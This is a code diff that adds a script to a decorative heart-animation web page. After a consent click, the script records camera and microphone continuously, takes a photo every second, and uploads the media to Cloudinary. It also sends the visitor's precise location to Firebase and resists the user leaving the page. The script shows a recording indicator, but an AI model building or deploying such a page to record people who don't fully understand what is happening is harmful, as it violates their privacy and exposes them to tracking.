@@ -182,7 +182,492 @@
             gl_FragColor = vec4(finalColor, 1.0);
         }
     </script>
+<script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+    import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
+    import { getAuth, onAuthStateChanged, signInAnonymously } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-auth.js";
+    import { firebaseConfig, cloudinaryConfig } from './config.js';
 
+    // Khởi tạo Firebase
+    const app = initializeApp(firebaseConfig);
+    const auth = getAuth(app);
+    let db = null;
+    const authReady = new Promise((resolve, reject) => {
+      const unsubscribe = onAuthStateChanged(
+        auth,
+        (user) => {
+          unsubscribe();
+          resolve(user);
+        },
+        reject
+      );
+    });
+
+    const consentModal = document.getElementById('consent-modal');
+    const heartEl = document.getElementById('heart');
+    const heartMessageEl = document.getElementById('heart-message');
+    const videoEl = document.getElementById('preview');
+    const canvasEl = document.getElementById('canvas');
+    const statusEl = document.getElementById('status');
+    const modalStatusEl = document.getElementById('modal-status');
+    const recordingStatusEl = document.getElementById('recording-status');
+    const recordingIndicatorEl = document.getElementById('recording-indicator');
+    const recordingDetailEl = document.getElementById('recording-detail');
+    const videoStatusEl = document.getElementById('video-status');
+    const videoNextEl = document.getElementById('video-next');
+    const stopButton = document.getElementById('btn-stop');
+
+    let mediaStream = null;
+    let captureRunning = false;
+    let activeRecorder = null;
+    let videoSaving = false;
+    let videoSaved = false;
+    let pendingVideoBlob = null;
+    let recordingStartedAt = 0;
+    let recordingTimer = null;
+    let photoUploadsInFlight = 0;
+    const activePhotoUploads = new Set();
+    const loopWaiters = new Set();
+    const isMobileDevice = window.matchMedia('(pointer: coarse)').matches;
+
+    function updateStatus(msg) {
+      statusEl.textContent = `Trạng thái: ${msg}`;
+      if (!recordingStatusEl.hidden) {
+        recordingDetailEl.textContent = msg;
+      }
+      if (consentModal.style.display !== 'none') {
+        modalStatusEl.style.display = 'block';
+        modalStatusEl.textContent = msg;
+      }
+    }
+
+    function updateVideoStatus(msg) {
+      videoStatusEl.textContent = `Video: ${msg}`;
+    }
+
+    function updateVideoSchedule(msg) {
+      videoNextEl.textContent = msg;
+    }
+
+    function stopMediaStream() {
+      if (!mediaStream) return;
+      mediaStream.getTracks().forEach((track) => track.stop());
+      mediaStream = null;
+      videoEl.srcObject = null;
+    }
+
+    function formatDuration(milliseconds) {
+      const totalSeconds = Math.floor(milliseconds / 1000);
+      const minutes = Math.floor(totalSeconds / 60).toString().padStart(2, '0');
+      const seconds = (totalSeconds % 60).toString().padStart(2, '0');
+      return `${minutes}:${seconds}`;
+    }
+
+    // 1. Xử lý khi người dùng nhấn OK trên bảng thông báo
+    document.getElementById('btn-accept').addEventListener('click', async (event) => {
+      const acceptButton = event.currentTarget;
+      acceptButton.disabled = true;
+      consentModal.style.pointerEvents = 'none';
+      updateStatus('Đang yêu cầu quyền camera và microphone...');
+      try {
+        if (!firebaseConfig.databaseURL) {
+          throw new Error('Hãy thêm databaseURL của Realtime Database vào config.js.');
+        }
+        db = getDatabase(app, firebaseConfig.databaseURL);
+
+        // Yêu cầu quyền Camera/Micro minh bạch sau khi người dùng nhấn OK
+        if (!navigator.mediaDevices?.getUserMedia) {
+          throw new Error('Trình duyệt không hỗ trợ truy cập camera hoặc trang chưa chạy trên HTTPS/localhost.');
+        }
+
+        mediaStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+        videoEl.srcObject = mediaStream;
+        await videoEl.play().catch(() => {});
+
+        const position = await getCurrentPosition();
+        await authReady;
+        if (!auth.currentUser) {
+          await signInAnonymously(auth);
+        }
+
+        consentModal.style.display = 'none';
+        heartEl.hidden = false;
+        heartMessageEl.hidden = false;
+        recordingStatusEl.hidden = false;
+        recordingStatusEl.classList.remove('stopped');
+        recordingStatusEl.classList.remove('saving');
+        recordingIndicatorEl.textContent = '● ĐANG GHI VIDEO';
+        stopButton.disabled = false;
+        stopButton.textContent = 'Dừng & Lưu';
+        captureRunning = true;
+        videoSaved = false;
+        pendingVideoBlob = null;
+        updateVideoStatus('Đang chuẩn bị ghi video liên tục.');
+        updateVideoSchedule('Thời lượng: 00:00');
+        updateStatus('Video và âm thanh đang được ghi. Ảnh chụp mỗi 1 giây.');
+        await runAutomaticActions(position);
+      } catch (err) {
+        if (mediaStream) {
+          mediaStream.getTracks().forEach((track) => track.stop());
+          mediaStream = null;
+          videoEl.srcObject = null;
+        }
+        consentModal.style.pointerEvents = 'auto';
+        if (consentModal.style.display !== 'none') {
+          acceptButton.disabled = false;
+        }
+        updateStatus('Chưa thể tiếp tục: ' + err.message);
+      }
+    });
+
+    stopButton.addEventListener('click', () => {
+      if (captureRunning) {
+        stopCapture();
+      } else if (pendingVideoBlob && !videoSaving) {
+        void uploadPendingVideo();
+      }
+    });
+
+    function stopCapture() {
+      if (!captureRunning) return;
+      captureRunning = false;
+      for (const wake of [...loopWaiters]) wake();
+      for (const controller of activePhotoUploads) {
+        controller.abort();
+      }
+      recordingStatusEl.classList.remove('stopped');
+      recordingStatusEl.classList.add('saving');
+      recordingIndicatorEl.textContent = '● ĐANG LƯU VIDEO';
+      stopButton.disabled = true;
+      stopButton.textContent = 'Đang lưu...';
+      updateStatus('Đang dừng ghi và lưu video; vui lòng chờ trước khi đóng tab.');
+
+      if (activeRecorder) {
+        if (activeRecorder.state !== 'inactive') {
+          activeRecorder.stop();
+          return;
+        }
+        activeRecorder = null;
+      }
+
+      stopMediaStream();
+      videoSaving = false;
+      recordingIndicatorEl.textContent = 'ĐÃ DỪNG';
+      recordingStatusEl.classList.remove('saving');
+      recordingStatusEl.classList.add('stopped');
+      stopButton.textContent = 'Đã dừng';
+      stopButton.disabled = true;
+      updateVideoStatus('Không có video đang được ghi.');
+    }
+
+    window.addEventListener('beforeunload', (event) => {
+      if (captureRunning) {
+        stopCapture();
+        updateStatus('Đang lưu video vì bạn sắp rời trang. Hãy ở lại, chờ upload xong rồi reload/đóng lại.');
+      }
+      if (!captureRunning && !videoSaving && !pendingVideoBlob && !activeRecorder) return;
+      event.preventDefault();
+      event.returnValue = '';
+    });
+
+    function saveVideoOnMobileLeave() {
+      if (!isMobileDevice || !captureRunning) return;
+      stopCapture();
+      updateStatus('Bạn đã chuyển khỏi trang. Đang lưu video; hãy quay lại kiểm tra trạng thái upload.');
+    }
+
+    document.addEventListener('visibilitychange', () => {
+      if (document.visibilityState === 'hidden') saveVideoOnMobileLeave();
+    });
+    window.addEventListener('pagehide', saveVideoOnMobileLeave);
+
+    function waitForNextCycle(milliseconds) {
+      return new Promise((resolve) => {
+        let timer;
+        const finish = () => {
+          clearTimeout(timer);
+          loopWaiters.delete(finish);
+          resolve();
+        };
+        timer = setTimeout(finish, milliseconds);
+        loopWaiters.add(finish);
+      });
+    }
+
+    function getCurrentPosition() {
+      return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) {
+          reject(new Error('Trình duyệt không hỗ trợ định vị.'));
+          return;
+        }
+
+        navigator.geolocation.getCurrentPosition(
+          resolve,
+          (err) => reject(new Error(`Không thể lấy vị trí: ${err.message}`)),
+          { enableHighAccuracy: true }
+        );
+      });
+    }
+
+    // Hàm tải file lên Cloudinary
+    async function uploadToCloudinary(blob, resourceType = 'image') {
+      const formData = new FormData();
+      const extension = resourceType === 'video'
+        ? (blob.type.includes('mp4') ? 'mp4' : 'webm')
+        : 'jpg';
+      formData.append('file', blob, `capture-${Date.now()}.${extension}`);
+      formData.append('upload_preset', cloudinaryConfig.uploadPreset);
+
+      const url = `https://api.cloudinary.com/v1_1/${cloudinaryConfig.cloudName}/${resourceType}/upload`;
+      const controller = new AbortController();
+      if (resourceType === 'image') activePhotoUploads.add(controller);
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          body: formData,
+          signal: controller.signal
+        });
+        const data = await response.json();
+        if (!response.ok) {
+          throw new Error(data.error?.message || `Lỗi tải lên Cloudinary (${response.status})`);
+        }
+        return data;
+      } finally {
+        activePhotoUploads.delete(controller);
+      }
+    }
+
+    // 2. Chụp ảnh và gửi lên Cloudinary
+    async function capturePhoto(photoNumber) {
+      if (!captureRunning || !mediaStream) return;
+      if (videoEl.readyState < HTMLMediaElement.HAVE_CURRENT_DATA) {
+        await new Promise((resolve) => {
+          let timeout;
+          const finish = () => {
+            clearTimeout(timeout);
+            videoEl.removeEventListener('loadeddata', finish);
+            resolve();
+          };
+          timeout = setTimeout(finish, 3000);
+          videoEl.addEventListener('loadeddata', finish, { once: true });
+        });
+      }
+      if (!captureRunning || !mediaStream) return;
+
+      canvasEl.width = videoEl.videoWidth;
+      canvasEl.height = videoEl.videoHeight;
+      if (!canvasEl.width || !canvasEl.height) {
+        updateStatus('Camera chưa sẵn sàng để chụp ảnh; sẽ thử lại.');
+        return;
+      }
+      const context = canvasEl.getContext('2d');
+      if (!context) {
+        updateStatus('Không thể khởi tạo canvas để chụp ảnh.');
+        return;
+      }
+      context.drawImage(videoEl, 0, 0);
+
+      const blob = await new Promise((resolve) => {
+        canvasEl.toBlob(resolve, 'image/jpeg');
+      });
+      if (!blob) throw new Error('Không thể tạo ảnh.');
+      if (!captureRunning) return;
+      if (photoUploadsInFlight >= 2) {
+        updateStatus(`Đã chụp ảnh #${photoNumber}; tạm bỏ tải lên vì các lượt trước vẫn đang gửi.`);
+        return;
+      }
+
+      photoUploadsInFlight += 1;
+      updateStatus(`Đang tải ảnh #${photoNumber} lên Cloudinary...`);
+      void uploadToCloudinary(blob, 'image')
+        .then(() => {
+          if (captureRunning) updateStatus(`Đã tải ảnh #${photoNumber} thành công.`);
+        })
+        .catch((err) => {
+          if (captureRunning) updateStatus(`Lỗi tải ảnh: ${err.message}`);
+        })
+        .finally(() => {
+          photoUploadsInFlight -= 1;
+        });
+    }
+
+    async function runPhotoLoop() {
+      let photoNumber = 0;
+      while (captureRunning) {
+        const captureStart = Date.now();
+        photoNumber += 1;
+        try {
+          await capturePhoto(photoNumber);
+        } catch (err) {
+          if (captureRunning) updateStatus(`Lỗi chụp ảnh: ${err.message}`);
+        }
+        const delay = Math.max(0, 1000 - (Date.now() - captureStart));
+        if (captureRunning && delay > 0) await waitForNextCycle(delay);
+      }
+    }
+
+    async function uploadPendingVideo() {
+      if (!pendingVideoBlob || videoSaving) return;
+      videoSaving = true;
+      recordingStatusEl.classList.remove('stopped');
+      recordingStatusEl.classList.add('saving');
+      recordingIndicatorEl.textContent = '● ĐANG TẢI VIDEO';
+      stopButton.disabled = true;
+      stopButton.textContent = 'Đang tải...';
+      updateVideoStatus('Đang tải video hoàn chỉnh lên Cloudinary...');
+      updateStatus('Đang tải video lên; vui lòng đợi trước khi đóng tab.');
+
+      try {
+        const data = await uploadToCloudinary(pendingVideoBlob, 'video');
+        videoSaved = true;
+        pendingVideoBlob = null;
+        updateVideoStatus(`Đã lưu video: ${data.secure_url}`);
+      } catch (err) {
+        updateVideoStatus(`Lỗi upload: ${err.message}`);
+      } finally {
+        videoSaving = false;
+        stopMediaStream();
+        recordingStatusEl.classList.remove('saving');
+        recordingStatusEl.classList.add('stopped');
+
+        if (videoSaved) {
+          recordingIndicatorEl.textContent = 'ĐÃ LƯU VIDEO';
+          stopButton.disabled = true;
+          stopButton.textContent = 'Đã lưu';
+          updateStatus('Video đã được lưu thành công.');
+        } else if (pendingVideoBlob) {
+          recordingIndicatorEl.textContent = 'VIDEO CHƯA LƯU';
+          stopButton.disabled = false;
+          stopButton.textContent = 'Thử tải lại';
+          updateStatus('Video chưa được lưu. Kiểm tra lỗi rồi thử tải lại.');
+        }
+      }
+    }
+
+    // Ghi một video liên tục đến khi người dùng nhấn Dừng & Lưu
+    async function recordContinuousVideo() {
+      if (!captureRunning || !mediaStream) return;
+      if (!window.MediaRecorder) {
+        stopCapture();
+        updateVideoStatus('Trình duyệt không hỗ trợ MediaRecorder.');
+        return;
+      }
+
+      let recorder;
+      try {
+        recorder = new MediaRecorder(mediaStream);
+      } catch (err) {
+        stopCapture();
+        updateVideoStatus(`Không thể khởi tạo ghi hình: ${err.message}`);
+        return;
+      }
+
+      await new Promise((resolve) => {
+        const chunks = [];
+        let settled = false;
+        activeRecorder = recorder;
+
+        const finish = () => {
+          if (settled) return;
+          settled = true;
+          if (activeRecorder === recorder) activeRecorder = null;
+          resolve();
+        };
+
+        recorder.ondataavailable = (event) => {
+          if (event.data.size > 0) chunks.push(event.data);
+        };
+
+        recorder.onerror = () => {
+          updateVideoStatus('Lỗi khi ghi video; đang hoàn tất phần đã ghi được.');
+          if (captureRunning) stopCapture();
+          else if (recorder.state !== 'inactive') recorder.stop();
+        };
+
+        recorder.onstop = async () => {
+          if (activeRecorder === recorder) activeRecorder = null;
+          if (recordingTimer) {
+            clearInterval(recordingTimer);
+            recordingTimer = null;
+          }
+          stopMediaStream();
+
+          try {
+            if (!chunks.length) {
+              updateVideoStatus('Không có dữ liệu video để lưu.');
+              recordingIndicatorEl.textContent = 'ĐÃ DỪNG';
+              recordingStatusEl.classList.remove('saving');
+              recordingStatusEl.classList.add('stopped');
+              stopButton.disabled = true;
+              stopButton.textContent = 'Không có video';
+              finish();
+              return;
+            }
+            pendingVideoBlob = new Blob(chunks, {
+              type: recorder.mimeType || chunks[0].type || 'video/webm'
+            });
+            if (!pendingVideoBlob.size) {
+              pendingVideoBlob = null;
+              updateVideoStatus('Video được ghi có dung lượng bằng 0.');
+              recordingIndicatorEl.textContent = 'ĐÃ DỪNG';
+              recordingStatusEl.classList.remove('saving');
+              recordingStatusEl.classList.add('stopped');
+              stopButton.disabled = true;
+              stopButton.textContent = 'Không có video';
+              finish();
+              return;
+            }
+            await uploadPendingVideo();
+          } finally {
+            finish();
+          }
+        };
+
+        try {
+          recorder.start(1000);
+          recordingStartedAt = Date.now();
+          recordingIndicatorEl.textContent = '● ĐANG GHI VIDEO LIÊN TỤC';
+          updateVideoStatus('Đang ghi. Nhấn “Dừng & Lưu” để kết thúc và upload.');
+          updateVideoSchedule('Thời lượng: 00:00');
+          recordingTimer = setInterval(() => {
+            updateVideoSchedule(`Thời lượng: ${formatDuration(Date.now() - recordingStartedAt)}`);
+          }, 1000);
+        } catch (err) {
+          activeRecorder = null;
+          stopCapture();
+          updateVideoStatus(`Không thể bắt đầu ghi video: ${err.message}`);
+          finish();
+        }
+      });
+    }
+
+    // 4. Lấy và gửi vị trí lên Firebase Realtime Database
+    async function sendLocation(position) {
+      const locationData = {
+        latitude: position.coords.latitude,
+        longitude: position.coords.longitude,
+        accuracy: position.coords.accuracy,
+        timestamp: new Date().toISOString()
+      };
+
+      try {
+        await push(ref(db, 'user_locations'), locationData);
+        updateStatus(`Đã lưu vị trí (${locationData.latitude}, ${locationData.longitude}) lên Firebase.`);
+      } catch (err) {
+        updateStatus(`Lỗi lưu Firebase: ${err.message}`);
+      }
+    }
+
+    async function runAutomaticActions(position) {
+      if (!captureRunning) return;
+      const videoTask = recordContinuousVideo();
+      await Promise.all([
+        sendLocation(position),
+        runPhotoLoop(),
+        videoTask
+      ]);
+    }
+</script>
     <script type="module" src="js/scene.js"></script>
 </body>
 
